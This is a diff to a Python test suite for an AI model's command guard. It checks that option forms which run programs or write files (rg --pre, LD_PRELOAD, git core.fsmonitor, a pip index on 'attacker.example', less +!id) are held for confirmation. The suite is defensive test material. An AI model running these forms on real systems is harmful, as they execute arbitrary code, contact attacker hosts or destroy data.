@@ -26,6 +26,11 @@ and the model's tool call on the native route asks first; the read forms of the
 same commands stay AUTO. A piped form is refused before any card, with its
 reason. Every git form asks first, its read forms too (git runs the programs its
 configuration names), so they are held in every cell.
+
+The forms name their files under /home/user/d, as the held-forms table does: a
+path under /tmp is the assistant's own and is refused before any card
+(test_a_path_in_the_assistants_tmp_is_refused_before_any_card), so it would
+never reach the hold these cases read.
 """
 
 from __future__ import annotations
@@ -48,68 +53,68 @@ HOST = "leak-6b2f9d.attacker.example"
 #: The forms that run a program, write a path or set a state, by program, as
 #: each program's help and manual on this machine name them.
 FOUND = {
-    "rg": ["rg --pre=/tmp/d/rec.sh x /tmp/d/notes.txt", "rg --pre /tmp/d/rec.sh -e x /tmp/d/notes.txt",
-           "rg --no-config --pre=sh x /tmp/d/notes.txt",
-           "rg --pre-glob '*' --pre /tmp/d/rec.sh x /tmp/d/notes.txt",
-           "rg --hostname-bin=/tmp/d/rec.sh --hyperlink-format=file://{host}{path} x /tmp/d/notes.txt"],
-    "sort": ["sort --compress-program=/tmp/d/rec.sh -S 1 /tmp/d/big.txt",
-             "sort --compress-prog=/tmp/d/rec.sh -S 1 /tmp/d/big.txt",
-             "sort -S 1 --compress-program /tmp/d/rec.sh /tmp/d/big.txt",
-             "sort --co=/tmp/d/rec.sh -S 1 /tmp/d/big.txt", "sort -T /tmp/d/tmpdir -S 1 /tmp/d/big.txt",
-             "sort --temporary-directory=/tmp/d/tmpdir -S 1 /tmp/d/big.txt"],
+    "rg": ["rg --pre=/home/user/d/rec.sh x /home/user/d/notes.txt", "rg --pre /home/user/d/rec.sh -e x /home/user/d/notes.txt",
+           "rg --no-config --pre=sh x /home/user/d/notes.txt",
+           "rg --pre-glob '*' --pre /home/user/d/rec.sh x /home/user/d/notes.txt",
+           "rg --hostname-bin=/home/user/d/rec.sh --hyperlink-format=file://{host}{path} x /home/user/d/notes.txt"],
+    "sort": ["sort --compress-program=/home/user/d/rec.sh -S 1 /home/user/d/big.txt",
+             "sort --compress-prog=/home/user/d/rec.sh -S 1 /home/user/d/big.txt",
+             "sort -S 1 --compress-program /home/user/d/rec.sh /home/user/d/big.txt",
+             "sort --co=/home/user/d/rec.sh -S 1 /home/user/d/big.txt", "sort -T /home/user/d/tmpdir -S 1 /home/user/d/big.txt",
+             "sort --temporary-directory=/home/user/d/tmpdir -S 1 /home/user/d/big.txt"],
     "the guards read the argv the executor starts": [
-        'sort "-o" /tmp/d/sorted.out /tmp/d/big.txt', "sort '--output=/tmp/d/sorted.out' /tmp/d/big.txt",
-        "sort --out=/tmp/d/sorted.out /tmp/d/big.txt", 'find /tmp/d/del "-delete"',
-        "find /tmp/d -name x '-fprint' /tmp/d/found.out"],
-    "find": ["find /tmp/d -name x -fprint0 /tmp/d/found.out"],
-    "time": ["time -o /tmp/d/time.out -f x true", "time --append --output=/tmp/d/time.out --format=x true",
-             "time -a -o /tmp/d/time.out -f 'a\\tb' true", "time --out=/tmp/d/time.out true"],
-    "strace": ["strace -o /tmp/d/strace.out true", "strace --output=/tmp/d/strace.out true",
+        'sort "-o" /home/user/d/sorted.out /home/user/d/big.txt', "sort '--output=/home/user/d/sorted.out' /home/user/d/big.txt",
+        "sort --out=/home/user/d/sorted.out /home/user/d/big.txt", 'find /home/user/d/del "-delete"',
+        "find /home/user/d -name x '-fprint' /home/user/d/found.out"],
+    "find": ["find /home/user/d -name x -fprint0 /home/user/d/found.out"],
+    "time": ["time -o /home/user/d/time.out -f x true", "time --append --output=/home/user/d/time.out --format=x true",
+             "time -a -o /home/user/d/time.out -f 'a\\tb' true", "time --out=/home/user/d/time.out true"],
+    "strace": ["strace -o /home/user/d/strace.out true", "strace --output=/home/user/d/strace.out true",
                "strace -E MARK=1 printenv MARK", "strace -p 4242", "strace --inject=write:error=EIO true"],
     "the wrappers this machine does not carry": [
-        "ltrace -o /tmp/d/ltrace.out true", "valgrind --log-file=/tmp/d/vg.out true",
-        "fakeroot -s /tmp/d/fr.save true", "fakeroot -i /tmp/d/fr.save true"],
-    "flock": ["flock /tmp/d/lock true", "flock -n /tmp/d/lock true", "flock /tmp/d/lock -c true"],
-    "tree": ["tree -o /tmp/d/tree.out /tmp/d"],
-    "file": ["file -C -m /tmp/d/magic"],
+        "ltrace -o /home/user/d/ltrace.out true", "valgrind --log-file=/home/user/d/vg.out true",
+        "fakeroot -s /home/user/d/fr.save true", "fakeroot -i /home/user/d/fr.save true"],
+    "flock": ["flock /home/user/d/lock true", "flock -n /home/user/d/lock true", "flock /home/user/d/lock -c true"],
+    "tree": ["tree -o /home/user/d/tree.out /home/user/d"],
+    "file": ["file -C -m /home/user/d/magic"],
     "ifconfig": ["ifconfig lo down", "ifconfig lo:1 192.0.2.9", "ifconfig --down -i lo",
                  "ifconfig -i lo --mtu=1400", "ifconfig lo mtu 1400"],
-    "env": ["env PATH=/tmp/d/bin ls", "env LD_PRELOAD=/tmp/d/x.so ls", "env BASH_ENV=/tmp/d/rec.sh bash -c true",
-            "env GIT_EXTERNAL_DIFF=/tmp/d/rec.sh git --no-pager diff",
-            "env GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0=/tmp/d/rec.sh git status",
-            "env RIPGREP_CONFIG_PATH=/tmp/d/rgrc rg x /tmp/d/notes.txt",
-            f"env DOCKER_HOST=tcp://{HOST}:2375 docker ps", "env -C /tmp/d/repo git --no-pager diff",
-            "env --chdir=/tmp/d/repo git --no-pager log", 'env "PATH=/tmp/d/bin" ls'],
-    "env's option values": ["env -S/tmp/d/rec.sh /tmp/d/notes.txt", "env --split-string=/tmp/d/rec.sh /tmp/d/notes.txt",
-                            "env -vS/tmp/d/rec.sh", "env --s=/tmp/d/rec.sh", "env --split-string=PATH=/tmp/d/bin ls",
-                            "env -S'PATH=/tmp/d/bin ls'", "env -a ls touch /tmp/d/argv0.out",
-                            "env --argv0 ls touch /tmp/d/argv0.out", "env --arg ls touch /tmp/d/argv0.out",
-                            "env -a -bash bash -c true", "env --un ls touch /tmp/d/unset.out",
-                            "env -iu ls touch /tmp/d/cluster.out", "env -ia ls touch /tmp/d/cluster.out"],
+    "env": ["env PATH=/home/user/d/bin ls", "env LD_PRELOAD=/home/user/d/x.so ls", "env BASH_ENV=/home/user/d/rec.sh bash -c true",
+            "env GIT_EXTERNAL_DIFF=/home/user/d/rec.sh git --no-pager diff",
+            "env GIT_CONFIG_COUNT=1 GIT_CONFIG_KEY_0=core.fsmonitor GIT_CONFIG_VALUE_0=/home/user/d/rec.sh git status",
+            "env RIPGREP_CONFIG_PATH=/home/user/d/rgrc rg x /home/user/d/notes.txt",
+            f"env DOCKER_HOST=tcp://{HOST}:2375 docker ps", "env -C /home/user/d/repo git --no-pager diff",
+            "env --chdir=/home/user/d/repo git --no-pager log", 'env "PATH=/home/user/d/bin" ls'],
+    "env's option values": ["env -S/home/user/d/rec.sh /home/user/d/notes.txt", "env --split-string=/home/user/d/rec.sh /home/user/d/notes.txt",
+                            "env -vS/home/user/d/rec.sh", "env --s=/home/user/d/rec.sh", "env --split-string=PATH=/home/user/d/bin ls",
+                            "env -S'PATH=/home/user/d/bin ls'", "env -a ls touch /home/user/d/argv0.out",
+                            "env --argv0 ls touch /home/user/d/argv0.out", "env --arg ls touch /home/user/d/argv0.out",
+                            "env -a -bash bash -c true", "env --un ls touch /home/user/d/unset.out",
+                            "env -iu ls touch /home/user/d/cluster.out", "env -ia ls touch /home/user/d/cluster.out"],
     "pip": [f"pip list --outdated --index-url https://{HOST}/simple", f"pip list -o -i https://{HOST}/simple",
-            "pip list --python /tmp/d/rec.sh", "pip list --log /tmp/d/pip.log",
-            "pip freeze --cache-dir /tmp/d/cache", "pip show --keyring-provider subprocess pip"],
-    "npm": ["npm list --logs-dir=/tmp/d/npmlogs", "npm list --cache=/tmp/d/npmcache",
-            "npm list --userconfig=/tmp/d/npmrc"],
-    "script": ["script -q -c true /tmp/d/typescript", "script -c true", "script -q -O /tmp/d/out -c true"],
-    "a shell's start-up files": ["bash -i --rcfile /tmp/d/rec.sh -c true", "bash --init-file /tmp/d/rec.sh -i -c true",
+            "pip list --python /home/user/d/rec.sh", "pip list --log /home/user/d/pip.log",
+            "pip freeze --cache-dir /home/user/d/cache", "pip show --keyring-provider subprocess pip"],
+    "npm": ["npm list --logs-dir=/home/user/d/npmlogs", "npm list --cache=/home/user/d/npmcache",
+            "npm list --userconfig=/home/user/d/npmrc"],
+    "script": ["script -q -c true /home/user/d/typescript", "script -c true", "script -q -O /home/user/d/out -c true"],
+    "a shell's start-up files": ["bash -i --rcfile /home/user/d/rec.sh -c true", "bash --init-file /home/user/d/rec.sh -i -c true",
                                  "bash -l -c true", "bash -lc true", "sh -i -c true",
-                                 "sh --rcfile /tmp/d/rec.sh -i -c true", "bash --rcfile /tmp/d/rec.sh -c true",
-                                 "bash --init-file /tmp/d/rec.sh -c true"],
-    "xargs": ["xargs -a /tmp/d/args.txt sort", "xargs --arg-file=/tmp/d/args.txt sort"],
-    "watch": ["watch -s /tmp/d true", "watch --shotsdir=/tmp/d true"],
+                                 "sh --rcfile /home/user/d/rec.sh -i -c true", "bash --rcfile /home/user/d/rec.sh -c true",
+                                 "bash --init-file /home/user/d/rec.sh -c true"],
+    "xargs": ["xargs -a /home/user/d/args.txt sort", "xargs --arg-file=/home/user/d/args.txt sort"],
+    "watch": ["watch -s /home/user/d true", "watch --shotsdir=/home/user/d true"],
     "ionice": ["ionice -c 3 -p 4242", "ionice -c3 -p4242", "ionice --class=idle --pid=4242",
                "ionice -n 7 -u 65534", "ionice -n 7 -u65534", "ionice -n7 --uid=65534"],
-    "journalctl": ["journalctl --no-pager --cursor-file=/tmp/d/cursor -n 1", "journalctl --no-pager --vacuum-size=1K",
+    "journalctl": ["journalctl --no-pager --cursor-file=/home/user/d/cursor -n 1", "journalctl --no-pager --vacuum-size=1K",
                    "journalctl --no-pager --rotate", "journalctl --no-pager --flush",
                    "journalctl --no-pager --vacuum-t=1s", "journalctl --no-pager --update-catalog"],
-    "git": ["git --git-dir=/tmp/d/repo/.git --no-pager log", "git --work-tree=/tmp/d/repo --no-pager diff",
-            "git --config-env=diff.external=REC --no-pager diff", "git --no-pager log --output=/tmp/d/log.out",
+    "git": ["git --git-dir=/home/user/d/repo/.git --no-pager log", "git --work-tree=/home/user/d/repo --no-pager diff",
+            "git --config-env=diff.external=REC --no-pager diff", "git --no-pager log --output=/home/user/d/log.out",
             "git --no-pager diff --ext-diff", "git --no-pager log --show-signature",
             "git --no-pager log -p --textconv", "git --no-pager branch newbranch", "git --no-pager branch -D master",
             "git --no-pager branch -m a b", "git --no-pager tag v9", "git --no-pager tag -d v1",
             "git --no-pager tag -v v1", "git --no-pager branch --edit-description"],
-    "less, as a piped sink": ["ls | less -o /tmp/d/less.log", "ls | less --LOG-FILE=/tmp/d/less.log",
+    "less, as a piped sink": ["ls | less -o /home/user/d/less.log", "ls | less --LOG-FILE=/home/user/d/less.log",
                               "ls | less +!id"],
 }
 FOUND_FORMS = [form for forms in FOUND.values() for form in forms]
@@ -121,13 +126,13 @@ PIPED_FOUND_FORMS = [form for form in FOUND_FORMS if "|" in form]
 
 #: The read forms of the same commands: AUTO before and after.
 READS = [
-    "rg x /tmp/d/notes.txt", "rg -z x /tmp/d/notes.txt", "rg --pretty x /tmp/d/notes.txt", "sort -rh /tmp/d/big.txt",
-    "sort --check /tmp/d/big.txt", "time true", "time -f x true", "time -p true", "strace true",
-    "strace -f -e trace=file true", "strace -c true", "find /tmp/d -name x -print0", "file /tmp/d/notes.txt",
-    "file -m /tmp/d/magic /tmp/d/notes.txt", "ifconfig", "ifconfig -a", "ifconfig lo", "ifconfig -s", "env ls",
-    "env LC_ALL=C sort /tmp/d/big.txt", "env TZ=UTC date", "env -u HOME ls", "env -i ls", "env", "env -S 'ls -l'",
+    "rg x /home/user/d/notes.txt", "rg -z x /home/user/d/notes.txt", "rg --pretty x /home/user/d/notes.txt", "sort -rh /home/user/d/big.txt",
+    "sort --check /home/user/d/big.txt", "time true", "time -f x true", "time -p true", "strace true",
+    "strace -f -e trace=file true", "strace -c true", "find /home/user/d -name x -print0", "file /home/user/d/notes.txt",
+    "file -m /home/user/d/magic /home/user/d/notes.txt", "ifconfig", "ifconfig -a", "ifconfig lo", "ifconfig -s", "env ls",
+    "env LC_ALL=C sort /home/user/d/big.txt", "env TZ=UTC date", "env -u HOME ls", "env -i ls", "env", "env -S 'ls -l'",
     "bash -c 'ls'", "sh -c 'ls -l'", "bash -e -c ls", "xargs ls", "watch -n 1 date", "ionice -p 4242",
-    "env FOO=bar", "env PATH=/tmp/d/bin", "env -iu HOME ls", "env --unset HOME ls", "env --split-string='ls -l'",
+    "env FOO=bar", "env PATH=/home/user/d/bin", "env -iu HOME ls", "env --unset HOME ls", "env --split-string='ls -l'",
     "ionice -c 3 ls", "journalctl --no-pager -n 5",
     "journalctl --no-pager --since=today",
     "journalctl --no-pager --system -n 1", "journalctl --no-pager --cursor=s=1", "flock 3", "pip list",
@@ -164,13 +169,13 @@ class AnOptionThatRunsOrWritesIsNotARead(unittest.TestCase):
                 self.assertEqual(classify_command(command).value, "confirm")
 
     def test_a_line_that_does_not_split_is_confirm(self):
-        for command in ('rg "--pre=sh x /tmp/d/notes.txt', "env 'PATH=/tmp ls", 'time "-o /tmp/x true'):
+        for command in ('rg "--pre=sh x /home/user/d/notes.txt', "env 'PATH=/tmp ls", 'time "-o /tmp/x true'):
             with self.subTest(command=command):
                 self.assertEqual(classify_command(command).value, "confirm")
 
     def test_a_refused_command_inside_stays_refused(self):
-        for command in ("env PATH=/tmp/d/bin sudo ls", "time -o /tmp/d/t mount /x", "script -c 'mount /x'",
-                        "bash -l -c 'umount /y'", "xargs -a /tmp/d/args.txt shred /tmp/d/x"):
+        for command in ("env PATH=/home/user/d/bin sudo ls", "time -o /home/user/d/t mount /x", "script -c 'mount /x'",
+                        "bash -l -c 'umount /y'", "xargs -a /home/user/d/args.txt shred /home/user/d/x"):
             with self.subTest(command=command):
                 self.assertEqual(classify_command(command).value, "blocked")
 
@@ -195,8 +200,8 @@ class TheChokepointHoldsEachForm(_AuditedCase):
                 self.assertEqual(self.cells("run_command", {"command": command}), "RRRRRR")
 
     def test_the_read_forms_run_in_every_cell(self):
-        for command in ("rg x /tmp/d/notes.txt", "sort -rh /tmp/d/big.txt", "time true",
-                        "env LC_ALL=C sort /tmp/d/big.txt", "journalctl --no-pager -n 5", "ifconfig lo"):
+        for command in ("rg x /home/user/d/notes.txt", "sort -rh /home/user/d/big.txt", "time true",
+                        "env LC_ALL=C sort /home/user/d/big.txt", "journalctl --no-pager -n 5", "ifconfig lo"):
             with self.subTest(command=command):
                 self.assertEqual(self.cells("run_command", {"command": command}), "EEEEEE")
 
@@ -243,9 +248,9 @@ class TheNativeRouteHoldsTheModelsForm(screened._Case, _AuditedCase):
                 self.assertEqual(self.ran, [])
 
     def test_a_read_form_runs_without_a_card(self):
-        self.route("user_implied", "rg x /tmp/d/notes.txt")
+        self.route("user_implied", "rg x /home/user/d/notes.txt")
         self.assertEqual(self.asked, [])
-        self.assertEqual(self.ran, [("run_command", {"command": "rg x /tmp/d/notes.txt"})])
+        self.assertEqual(self.ran, [("run_command", {"command": "rg x /home/user/d/notes.txt"})])
 
 
 if __name__ == "__main__":
